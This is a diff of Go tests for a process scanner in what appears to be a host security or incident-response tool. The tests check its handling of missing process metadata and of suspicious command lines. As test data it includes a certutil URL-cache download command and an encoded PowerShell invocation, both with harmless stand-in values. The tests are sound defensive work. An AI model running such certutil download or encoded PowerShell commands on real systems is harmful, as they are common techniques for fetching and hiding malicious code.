@@ -121,6 +121,18 @@ func TestAnalyseCmdlineBenign(t *testing.T) {
 	}
 }
 
+func TestCommandLinePatternDoesNotProveExecutionOutcome(t *testing.T) {
+	findings := analyseCmdline("certutil.exe", `certutil -urlcache -f https://example.test/a a`, "")
+	if len(findings) != 1 || findings[0].EvidenceClass != core.EvidenceAnomaly {
+		t.Fatalf("expected an observed syntax anomaly, got %+v", findings)
+	}
+	assessment := core.Assess([]core.Result{{Scanner: moduleName, Required: true,
+		Status: core.StatusSuccess, Findings: findings}}, true, false)
+	if assessment.Verdict != core.VerdictNoIndicators {
+		t.Fatalf("command-line syntax alone changed verdict to %s", assessment.Verdict)
+	}
+}
+
 func TestAnalyseCmdlineScopedSupportingSemantics(t *testing.T) {
 	tests := []struct {
 		name        string
@@ -362,6 +374,118 @@ func TestScanMetadataFailuresDoNotFabricateIdentity(t *testing.T) {
 	findings, err := s.Scan(context.Background(), &core.Config{IncludeSensitive: true})
 	if !errors.Is(err, core.ErrPartialCoverage) || len(findings) != 0 {
 		t.Fatalf("Scan() findings=%+v err=%v", findings, err)
+	}
+}
+
+func TestScanMinorMetadataGapIsAssessmentSufficient(t *testing.T) {
+	observed := time.Date(2026, 9, 8, 12, 0, 0, 0, time.UTC)
+	handles := make([]processHandle, 20)
+	for i := range handles {
+		handles[i] = fakeProcessHandle{
+			pid: int32(100 + i), name: "benign.exe", cmdline: "benign.exe",
+			exe: `C:\Program Files\Benign\benign.exe`, startMS: 1700000000000 + int64(i),
+		}
+	}
+	handles[0] = fakeProcessHandle{
+		pid: 100, name: "benign.exe", cmdline: "benign.exe",
+		exeErr: errors.New("process exited"), startMS: 1700000000000,
+	}
+
+	result := core.Run(context.Background(), processTestScanner(observed, handles...), &core.Config{})
+	if result.Status != core.StatusPartial || !result.AssessmentCoverageSufficient {
+		t.Fatalf("minor process metadata gap = %+v, want sufficient partial", result)
+	}
+}
+
+func TestScanMinorStartTimeGapRetainsMinimumIdentity(t *testing.T) {
+	observed := time.Date(2026, 9, 15, 12, 0, 0, 0, time.UTC)
+	handles := make([]processHandle, 40)
+	for i := range handles {
+		handles[i] = fakeProcessHandle{
+			pid: int32(200 + i), name: "benign.exe", cmdline: "benign.exe",
+			exe: `C:\Program Files\Benign\benign.exe`, startMS: 1700000000000 + int64(i),
+		}
+	}
+	handles[0] = fakeProcessHandle{
+		pid: 200, name: "protected.exe", nameErr: nil,
+		startTimeErr: errors.New("access denied"),
+	}
+
+	result := core.Run(context.Background(), processTestScanner(observed, handles...), &core.Config{})
+	if result.Status != core.StatusPartial || !result.AssessmentCoverageSufficient {
+		t.Fatalf("minor start-time gap = %+v, want sufficient partial with PID/name retained", result)
+	}
+}
+
+func TestScanSubstantialMetadataGapLimitsAssessment(t *testing.T) {
+	observed := time.Date(2026, 9, 8, 12, 0, 0, 0, time.UTC)
+	handles := make([]processHandle, 20)
+	for i := range handles {
+		handles[i] = fakeProcessHandle{
+			pid: int32(100 + i), name: "benign.exe", cmdline: "benign.exe",
+			exe: `C:\Program Files\Benign\benign.exe`, startMS: 1700000000000 + int64(i),
+		}
+	}
+	for i := 0; i < 2; i++ {
+		handles[i] = fakeProcessHandle{
+			pid: int32(100 + i), name: "benign.exe", cmdline: "benign.exe",
+			exeErr: errors.New("process exited"), startMS: 1700000000000 + int64(i),
+		}
+	}
+
+	result := core.Run(context.Background(), processTestScanner(observed, handles...), &core.Config{})
+	if result.Status != core.StatusPartial || result.AssessmentCoverageSufficient {
+		t.Fatalf("substantial process metadata gap = %+v, want limiting partial", result)
+	}
+}
+
+func TestScanSevenOf283MetadataGapIsVisibleAndAssessmentSufficient(t *testing.T) {
+	observed := time.Date(2026, 9, 15, 12, 0, 0, 0, time.UTC)
+	makeHandles := func(withThreatEvidence bool) []processHandle {
+		handles := make([]processHandle, 283)
+		for i := range handles {
+			handles[i] = fakeProcessHandle{
+				pid: int32(1000 + i), name: "benign.exe", cmdline: "benign.exe",
+				exe: `C:\Program Files\Benign\benign.exe`, startMS: 1700000000000 + int64(i),
+			}
+		}
+		for i := 0; i < 7; i++ {
+			handles[i] = fakeProcessHandle{
+				pid: int32(1000 + i), name: "protected.exe",
+				startTimeErr: errors.New("access denied"),
+			}
+		}
+		if withThreatEvidence {
+			handles[7] = fakeProcessHandle{
+				pid: 1007, name: "powershell.exe", cmdline: "powershell.exe -encodedcommand Zm9v",
+				exe: `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`, startMS: 1700000000007,
+			}
+		}
+		return handles
+	}
+
+	for _, tc := range []struct {
+		name               string
+		withThreatEvidence bool
+		wantVerdict        core.Verdict
+	}{
+		{name: "benign bounded gap", wantVerdict: core.VerdictNoIndicators},
+		{name: "syntax remains supporting", withThreatEvidence: true, wantVerdict: core.VerdictNoIndicators},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			result := core.Run(context.Background(), processTestScanner(observed, makeHandles(tc.withThreatEvidence)...), &core.Config{})
+			result.Required = true
+			if result.Status != core.StatusPartial || !result.AssessmentCoverageSufficient {
+				t.Fatalf("7/283 process result = %+v", result)
+			}
+			if !strings.Contains(result.Error, "process metadata unavailable for 7 of 283 observations") {
+				t.Fatalf("exact limitation missing: %q", result.Error)
+			}
+			assessment := core.Assess([]core.Result{result}, true, false)
+			if assessment.Verdict != tc.wantVerdict || assessment.Complete {
+				t.Fatalf("assessment = %+v, want verdict %s complete=false", assessment, tc.wantVerdict)
+			}
+		})
 	}
 }
 
